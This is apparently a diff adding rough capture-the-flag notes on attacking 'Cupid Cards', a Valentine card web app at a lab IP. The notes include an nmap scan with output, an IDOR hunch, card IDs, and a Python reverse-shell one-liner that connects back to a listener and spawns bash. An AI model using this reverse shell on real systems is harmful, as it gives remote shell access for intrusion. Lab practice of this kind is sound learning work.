@@ -1,0 +1,44 @@
+Cupid Cards
+
+My Dearest Hacker,
+Spread the love this Valentine's Day with CupidCards - the web app that lets you create personalised Valentine cards! Upload a photo, add a heartfelt message, and generate a custom card for that special someone.
+
+address: http://10.66.191.87:1337
+
+------------------------
+
+Firewall blocking default nmap scan, let's use:
+
+```
+nmap -p- 10.66.1911.87 -Pn
+
+
+Not shown: 65533 filtered ports
+PORT     STATE SERVICE
+22/tcp   open  ssh
+1337/tcp open  waste
+```
+
+Server:	Werkzeug/3.1.5 Python/3.12.3
+
+Card ID: 2fa0eeae
+
+This endpoint downloads the created card, possible IDOR if the file name should be known or predictable?
+/cards/<card_file_name>
+
+2nd card
+Card ID: 7171affa
+
+3r card (content identical to 2n):
+Card ID: cc15c4fb
+
+
+
+import os,pty,socket;
+
+s=socket.socket();
+s.connect(("10.65.76.228",4444));
+[os.dup2(s.fileno(),f)for f in(0,1,2)];
+pty.spawn("bash")
+
+Manipulating file extension or magic numbers makes the card generation error out.
